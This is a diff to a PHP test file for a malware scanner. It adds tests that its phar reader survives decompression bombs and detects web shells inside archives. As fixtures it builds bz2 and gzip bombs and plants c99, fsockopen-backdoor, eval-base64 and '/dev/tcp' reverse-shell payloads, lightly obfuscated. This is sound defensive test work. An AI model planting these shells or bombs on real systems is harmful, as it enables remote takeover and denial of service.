@@ -52,6 +52,36 @@ function t226_phar(string $stub, array $files, bool $gz = false, string $meta = 
     return $stub . pack('V', strlen($body)) . $body . $data;
 }
 
+/** A phar of entries already packed: [name, bytes as stored, stated size, flags]. A bomb states 10 bytes. */
+function t226_phar_raw(string $stub, array $entries): string
+{
+    $man = ''; $data = '';
+    foreach ($entries as [$n, $cc, $usize, $flag]) {
+        $man .= pack('V', strlen($n)) . $n . pack('VVVVVV', $usize, 0, strlen($cc), 0, 0x1B6 | $flag, 0);
+        $data .= $cc;
+    }
+    $body = pack('V', count($entries)) . "\x11\x00" . pack('V', 0x10000) . pack('V', 6) . 't.phar' . pack('V', 0) . $man;
+    return $stub . pack('V', strlen($body)) . $body . $data;
+}
+
+/** $mb MB of zeros, packed a megabyte at a time: the bomb is built without holding what it unpacks to. */
+function t226_bomb(string $kind, int $mb): string
+{
+    $z = str_repeat("\0", 1 << 20);
+    if ($kind === 'bz2') {
+        $fp = fopen('php://memory', 'w+');
+        $f = stream_filter_append($fp, 'bzip2.compress', STREAM_FILTER_WRITE, ['blocks' => 9]);
+        for ($i = 0; $i < $mb; $i++) { fwrite($fp, $z); }
+        stream_filter_remove($f);
+        rewind($fp);
+        return (string) stream_get_contents($fp);
+    }
+    $ctx = deflate_init($kind === 'gzip' ? ZLIB_ENCODING_GZIP : ZLIB_ENCODING_RAW, ['level' => 9]);
+    $o = '';
+    for ($i = 0; $i < $mb; $i++) { $o .= deflate_add($ctx, $z, ZLIB_NO_FLUSH); }
+    return $o . deflate_add($ctx, '', ZLIB_FINISH);
+}
+
 $shell  = str_replace('~', '', "<?php @ev~al(base~64_decode(\$_PO~ST['x'])); ");
 $halt   = "__HALT_COMPILER(); ?>\r\n";
 $benign = "<?php Phar::mapPhar('t.phar'); require 'phar://t.phar/src/main.php'; " . $halt;
@@ -113,6 +143,49 @@ unset($big, $many);
 $r = PharRead::read(t226_phar($benign, $lib), microtime(true) - 1);
 t_eq(false, $r['complete'], 'past the deadline the archive is not fully read');
 
+// Shakaal #25: decompression bombs. 100 MB of zeros packs into a few KB and
+// states a size of 10 bytes; the reader must stop at 20 MB, say "too large",
+// and never hold the 100 MB. 4.43.3's first cut called bzdecompress() and
+// gzinflate() unbounded: 435 bytes took the scan to 1.2 GB.
+$bz = function_exists('bzopen') && in_array('bzip2.*', stream_get_filters(), true);
+t_ok($bz || PHP_OS_FAMILY === 'Windows', 'PHP has bz2 here, so the bz2 cases run (only Windows dev PHP may lack it)');
+$bombs = ['a gzip-packed entry' => ['phar', 'raw', 0x1000], 'a whole-file gzip phar' => ['whole', 'gzip', 0]];
+if ($bz) { $bombs += ['a bz2-packed entry' => ['phar', 'bz2', 0x2000], 'a whole-file bz2 phar' => ['whole', 'bz2', 0]]; }
+$pyBombs = [];
+foreach ($bombs as $what => [$shape, $kind, $flag]) {
+    $c = t226_bomb($kind, 100);
+    $file = $shape === 'whole' ? $c : t226_phar_raw($benign, [['src/a.php', $c, 10, $flag]]);
+    $pyBombs[$what] = $file;
+    gc_collect_cycles();
+    $m0 = memory_get_usage();
+    if (function_exists('memory_reset_peak_usage')) { memory_reset_peak_usage(); }
+    $base = memory_get_peak_usage();
+    $t0 = microtime(true);
+    $r = PharRead::read($file);
+    $secs = microtime(true) - $t0;
+    $grew = (memory_get_peak_usage() - max($m0, function_exists('memory_reset_peak_usage') ? $m0 : $base)) >> 20;
+    t_ok(strlen($file) < 1 << 20, "$what: the bomb is " . strlen($file) . ' bytes for 100 MB');
+    t_eq(false, $r['complete'], "$what: not fully read");
+    t_contains($r['why'], 'too large', "$what: and the reason says too large");
+    t_ok($grew < 80, "$what: the reader held about {$grew} MB, not the 100 MB it unpacks to");
+    t_ok($secs < PharRead::MAX_SECONDS, sprintf('%s: and stopped in %.1f s', $what, $secs));
+    unset($c, $file, $r);
+}
+t_ok(PHP_OS_FAMILY === 'Windows' || $bz, 'the bz2 bombs were run');
+
+// Shakaal #27: a whole-file bz2 phar was read as "text", on compressed bytes.
+if ($bz) {
+    $fp = fopen('php://memory', 'w+');
+    $f = stream_filter_append($fp, 'bzip2.compress', STREAM_FILTER_WRITE);
+    fwrite($fp, t226_phar($benign, $lib)); stream_filter_remove($f); rewind($fp);
+    $r = PharRead::read((string) stream_get_contents($fp));
+    t_eq(['archive', 'phar', ['src/main.php'], true], [$r['kind'], $r['format'], array_column($r['entries'], 0), $r['complete']],
+         'a whole-file bz2 phar is opened like a gzip one, and its code read');
+    $r = PharRead::read(t226_phar_raw($benign, [['src/main.php', bzcompress("<?php echo 1;\n"), 14, 0x2000]]));
+    t_eq([['src/main.php', "<?php echo 1;\n"]], $r['entries'], 'a bz2-packed entry unpacks to its bytes');
+}
+t_eq('broken', PharRead::read("BZh9" . str_repeat('x', 40))['kind'], 'bz2 magic with no bz2 behind it is a broken archive, judged as text');
+
 // 3. The verdicts, in memory: the stub as a .php, the inside reported.
 $h = Heuristics::evaluate("$bin/x.phar", PharRead::read(t226_phar($shell . $halt, $lib))['stub']);
 $p = Heuristics::evaluate("$bin/x.php", $shell);
@@ -124,7 +197,32 @@ $src = t_fn_body((string) file_get_contents($repo . '/backend/lib/Scanner.php'),
 t_contains($src, 'FLAGGED_ONLY', 'a match inside an archive is recorded as report only');
 t_ok(strpos($src, 'applyThreatPolicy') === false && strpos($src, 'quarantine') === false, 'and is never handed to the policy that moves files');
 $src = t_fn_body((string) file_get_contents($repo . '/backend/lib/Scanner.php'), 'pharEntryVerdict', 'php');
-t_ok(strpos($src, 'flatOrder') === false, 'the flat patterns are not asked inside an archive (wp-cli and phpunit match stdin_exec)');
+t_contains($src, 'flatOrder', 'the flat shell patterns are asked inside an archive (Shakaal #26: c99, reverse and fsockopen shells were silent)');
+t_eq(['stdin_exec'], Scanner::ARCHIVE_QUIET, 'all but stdin_exec, which wp-cli.phar and phpunit.phar match on their own proc_open() helpers');
+// The shells Shakaal found silent, judged as entries of an archive.
+$inside = [
+    'c99_shell'        => str_replace('~', '', "<?php \$_G~ET['a'](\$_PO~ST['b']);"),
+    'backdoor_connect' => str_replace('~', '', "<?php \$s = fsoc~kopen(\$_G~ET['h'], 80);"),
+    'reverse_shell'    => str_replace('~', '', "<?php sys~tem('ba~sh -i >& /dev/tcp/192.0.2.1/4444 0>&1');"),
+];
+$sc = new Scanner();
+$ev = new ReflectionMethod($sc, 'pharEntryVerdict');
+if (PHP_VERSION_ID < 80100) { $ev->setAccessible(true); }
+foreach ($inside as $want => $c) {
+    $v = $ev->invoke($sc, "$bin/x.phar/index.php", $c);
+    t_ok($v !== null, "$want inside a phar is found (it was silent)" . ($v ? ': ' . $v['name'] : ''));
+}
+$genuineHelper = "<?php function run(\$c) { \$p = proc_open(\$c, [0 => STDIN, 1 => STDOUT, 2 => STDERR], \$pipes); return proc_close(\$p); }";
+t_eq(null, $ev->invoke($sc, "$bin/x.phar/vendor/x/Process.php", $genuineHelper), 'a CLI tool\'s own proc_open() helper inside stays silent');
+
+// Memory ceilings, so no other file can do what the bombs did.
+$sp = (string) file_get_contents($repo . '/backend/cron/scan.php');
+t_ok(preg_match("/scan_memory_mb.*\\n.*ini_set\\('memory_limit'/", $sp) === 1, 'the scan sets a memory_limit from scan_memory_mb (the CLI default is often -1)');
+t_ok(strpos($sp, "ini_set('memory_limit', \$sgMemMb") < strpos($sp, 'runPatternScan') || strpos($sp, 'runPatternScan') === false,
+     'before any file is read');
+$mm = preg_match('/^def main\(.*?(?=^def |\z)/ms', $mon, $mx) ? $mx[0] : '';
+t_contains($mm, 'apply_memory_cap(conn)', 'the monitor caps its own heap at start');
+t_contains($mon, 'except MemoryError:', 'and a file past the cap is "not fully checked", not a dead daemon');
 
 // 4. The monitor's reader is the same reader, case for case.
 $py = t_python();
@@ -136,6 +234,8 @@ if ($py !== null) {
     foreach ($cases as $k => $c) { $x = PharRead::read($c); $want[$k] = [$x['kind'], $x['format'], array_column($x['entries'], 0), $x['complete'], md5($x['stub'])]; }
     $jf = $ctx['sandbox'] . '/p226.json';
     file_put_contents($jf, json_encode(array_map('base64_encode', $cases)));
+    $bf = $ctx['sandbox'] . '/b226.json';
+    file_put_contents($bf, json_encode(array_map('base64_encode', $pyBombs)));
     $mf = $ctx['sandbox'] . '/p226.py';
     file_put_contents($mf, "import sys, os, json, base64, hashlib, importlib.util\nos.environ['SG_ROOT'] = sys.argv[3]\n"
         . "s = importlib.util.spec_from_file_location('m', sys.argv[1]); m = importlib.util.module_from_spec(s); s.loader.exec_module(m)\n"
@@ -150,11 +250,18 @@ if ($py !== null) {
         . "out['stub'] = list(m.heuristic(p, sh) or [None, None])\n"
         . "out['php'] = list(m.heuristic('$bin/x.php', sh) or [None, None])\n"
         . "out['inside'] = list(m.phar_inside(p, [('src/main.php', sh)]) or [None, None])\n"
+        . "import tracemalloc, time\n"
+        . "for k, c in json.load(open(sys.argv[4])).items():\n"
+        . "    tracemalloc.start(); t0 = time.time(); r = m.phar_read(base64.b64decode(c)); peak = tracemalloc.get_traced_memory()[1] >> 20; tracemalloc.stop()\n"
+        . "    out['bomb ' + k] = [r['complete'], 'too large' in r['why'], peak < 80, time.time() - t0 < m.PHAR_MAX_SECONDS, peak]\n"
+        . "for k, c in [('c99_shell', \"<?php $\" + \"_G~ET['a']($\" + \"_PO~ST['b']);\"), ('backdoor_connect', \"<?php $\" + \"s = fsoc~kopen($\" + \"_G~ET['h'], 80);\"),\n"
+        . "             ('reverse_shell', \"<?php sys~tem('ba~sh -i >& /dev/tcp/192.0.2.1/4444 0>&1');\")]:\n"
+        . "    out['flat ' + k] = list(m.phar_inside(p, [('index.php', c.replace('~', '').encode())]) or [None])\n"
         . "out['inside_clean'] = m.phar_inside(p, [('src/main.php', b'<?php function f() { return proc_open(\"x\", [STDIN, STDOUT, STDERR], $" . "p); }')])\n"
         . "print('JSON' + json.dumps(out))\n");
     $o = [];
     exec(escapeshellarg($py) . ' ' . escapeshellarg($mf) . ' ' . escapeshellarg($repo . '/backend/daemon/monitor.py') . ' '
-         . escapeshellarg($jf) . ' ' . escapeshellarg($ctx['sandbox']) . ' 2>&1', $o);
+         . escapeshellarg($jf) . ' ' . escapeshellarg($ctx['sandbox']) . ' ' . escapeshellarg($bf) . ' 2>&1', $o);
     $got = json_decode(substr((string) end($o), 4), true);
     t_ok(is_array($got), 'the monitor answered: ' . substr((string) end($o), 0, 120));
     $got = is_array($got) ? $got : [];
@@ -163,6 +270,12 @@ if ($py !== null) {
     t_eq($got['php'] ?? 'none', $got['stub'] ?? null, 'a shell stub: the monitor gives the .php verdict');
     t_ok(($got['stub'][0] ?? null) !== null, 'and that verdict is a finding');
     t_ok(($got['inside'][0] ?? null) !== null, 'a shell inside an archive is found by the monitor');
+    foreach (array_keys($pyBombs) as $what) {
+        $b = $got["bomb $what"] ?? null;
+        t_eq([false, true, true, true], is_array($b) ? array_slice($b, 0, 4) : null,
+             "monitor, $what: not fully read, too large, under 80 MB (" . ($b[4] ?? '?') . ' MB), in time');
+    }
+    foreach (array_keys($inside) as $k) { t_ok(($got["flat $k"][0] ?? null) !== null, "monitor: $k inside a phar is found (it was silent)"); }
     t_eq(null, array_key_exists('inside_clean', $got) ? $got['inside_clean'] : 'missing', 'a genuine proc_open helper inside an archive is not');
     $j = preg_match('/^def judge\(.*?(?=^def )/ms', $mon, $jm) ? $jm[0] : '';
     t_contains($j, '_PHAR_INSIDE.pop(path', 'a monitor finding from inside an archive only reports (judge full=True)');
@@ -180,6 +293,12 @@ if (!t_hostile_skip('the end-to-end scan of a shell .phar')) {
     file_put_contents("$d/textshell.phar", $shell);
     file_put_contents("$d/inside.phar", t226_phar($benign, ['src/main.php' => $shell, 'README.md' => 'x']));
     file_put_contents("$d/broken.phar", $bad);
+    // #26 and #27: a c99 shell inside; a whole-file bz2 phar with a shell inside; #25: a bz2 bomb.
+    file_put_contents("$d/c99.phar", t226_phar($benign, ['index.php' => $inside['c99_shell']]));
+    $fp = fopen('php://memory', 'w+'); $f = stream_filter_append($fp, 'bzip2.compress', STREAM_FILTER_WRITE);
+    fwrite($fp, t226_phar($benign, ['index.php' => $inside['reverse_shell']])); stream_filter_remove($f); rewind($fp);
+    file_put_contents("$d/bz.phar", (string) stream_get_contents($fp));
+    file_put_contents("$d/bomb.phar", t226_phar_raw($benign, [['src/a.php', t226_bomb('bz2', 400), 10, 0x2000]]));
     file_put_contents("$v/genuine.phar", t226_phar($benign, $lib, true));
     // PHP's own writer, all formats (phar.readonly is on by default: a child).
     $build = '$p = new Phar(' . var_export("$v/t.phar", true) . '); $p["src/main.php"] = "<?php echo 1;\n"; $p["README.md"] = "x";'
@@ -194,7 +313,12 @@ if (!t_hostile_skip('the end-to-end scan of a shell .phar')) {
     else { echo "  (SG_PHAR_DIR unset: composer/wp-cli/phpunit judged by the hand-off smoke, not here)\n"; }
 
     $job = (int) Database::insert('scan_jobs', ['scan_type' => 'full', 'status' => 'running', 'started_at' => time(), 'scan_path' => $home]);
+    gc_collect_cycles();
+    $m0 = memory_get_usage();
+    if (function_exists('memory_reset_peak_usage')) { memory_reset_peak_usage(); }
     (new Scanner())->runPatternScan($home, $job);
+    $grew = (memory_get_peak_usage() - $m0) >> 20;
+    t_ok($grew < 200, "the whole scan, a 400 MB bz2 bomb included, grew by {$grew} MB (it was 1.2 GB)");
     $row = function (string $f) {
         return Database::fetchOne('SELECT threat_name, status, action_taken, detail FROM threats WHERE file_path LIKE ? ORDER BY id DESC', ['%/' . $f]);
     };
@@ -213,6 +337,15 @@ if (!t_hostile_skip('the end-to-end scan of a shell .phar')) {
     $x = $row('bin/broken.phar');
     t_contains((string) ($x['detail'] ?? ''), 'could not be read as an archive', 'a broken archive\'s finding says it was read as text');
     $quiet = Database::fetchAll('SELECT file_path, threat_name FROM threats WHERE file_path LIKE ?', ['%/vendor/bin/%']);
+    foreach (['c99.phar' => 'c99', 'bz.phar' => 'reverse_shell'] as $f => $want) {
+        $x = $row("bin/$f");
+        t_eq(['active', Scanner::FLAGGED_ONLY], [$x['status'] ?? null, $x['action_taken'] ?? null], "$f: the $want shell inside is reported and left in place");
+    }
+    t_eq(null, $row('bin/bomb.phar'), 'the bomb is no finding');
+    $logs = '';
+    foreach (glob($ctx['sandbox'] . '/logs/*') ?: [] as $lf) { $logs .= (string) file_get_contents($lf); }
+    t_ok(preg_match('#Not fully checked by the rules: \S*bomb\.phar -- not fully read: src/a\.php is too large#', $logs) === 1,
+         'and is logged as not fully checked: too large');
     t_eq([], $quiet, 'genuine phars (hand-built, PHP-built, and SG_PHAR_DIR tools) stay silent');
 
     // The monitor, on the files as written.
@@ -220,12 +353,13 @@ if (!t_hostile_skip('the end-to-end scan of a shell .phar')) {
     file_put_contents("$d/m/x.phar", t226_phar($shell . $halt, $lib));
     file_put_contents("$d/m/inside.phar", t226_phar($benign, ['src/main.php' => $shell]));
     file_put_contents("$d/m/textshell.phar", $shell);
-    $paths = array_merge(["$d/m/x.phar", "$d/m/inside.phar", "$d/m/textshell.phar"], glob("$v/*.phar"));
+    copy("$d/c99.phar", "$d/m/c99.phar"); copy("$d/bz.phar", "$d/m/bz.phar"); copy("$d/bomb.phar", "$d/m/bomb.phar");
+    $paths = array_merge(["$d/m/x.phar", "$d/m/inside.phar", "$d/m/textshell.phar", "$d/m/c99.phar", "$d/m/bz.phar", "$d/m/bomb.phar"], glob("$v/*.phar"));
     $mf = $ctx['sandbox'] . '/m226.py';
-    file_put_contents($mf, "import sys, os, json, importlib.util\nos.environ['SG_ROOT'] = sys.argv[2]\n"
+    file_put_contents($mf, "import sys, os, json, resource, importlib.util\nos.environ['SG_ROOT'] = sys.argv[2]\n"
         . "s = importlib.util.spec_from_file_location('m', sys.argv[1]); m = importlib.util.module_from_spec(s); s.loader.exec_module(m)\n"
         . "out = []\nfor p in sys.argv[3:]:\n    h = m.scan(p) if m.interesting(p) else None\n"
-        . "    out.append([os.path.basename(p), h[0] if h else None, bool(m._PHAR_INSIDE.get(p))])\n"
+        . "    out.append([os.path.basename(p), h[0] if h else None, bool(m._PHAR_INSIDE.get(p)), resource.getrusage(resource.RUSAGE_SELF).ru_maxrss >> 10])\n"
         . "print('JSON' + json.dumps(out))\n");
     $o = [];
     exec('python3 ' . escapeshellarg($mf) . ' ' . escapeshellarg($repo . '/backend/daemon/monitor.py') . ' ' . escapeshellarg($ctx['sandbox'])
@@ -236,6 +370,10 @@ if (!t_hostile_skip('the end-to-end scan of a shell .phar')) {
     t_ok(($m[0][1] ?? null) !== null && empty($m[0][2]), 'monitor: a shell stub is a finding that acts');
     t_ok(($m[1][1] ?? null) !== null && !empty($m[1][2]), 'monitor: a shell inside is a finding marked report-only');
     t_ok(($m[2][1] ?? null) !== null, 'monitor: a plain-text shell named .phar is a finding');
-    $loud = array_values(array_filter(array_slice($m, 3), function ($e) { return $e[1] !== null; }));
+    t_ok(($m[3][1] ?? null) !== null && !empty($m[3][2]), 'monitor: a c99 shell inside is reported only');
+    t_ok(($m[4][1] ?? null) !== null && !empty($m[4][2]), 'monitor: a whole-file bz2 phar is opened, its shell reported only');
+    t_eq(null, isset($m[5]) ? $m[5][1] : 'missing', 'monitor: the bomb is no finding');
+    t_ok(($m[5][3] ?? 999) < 200, 'monitor: and its peak stayed under 200 MB (' . ($m[5][3] ?? '?') . ' MB; it was 422)');
+    $loud = array_values(array_filter(array_slice($m, 6), function ($e) { return $e[1] !== null; }));
     t_eq([], $loud, 'monitor: genuine phars stay silent');
 }
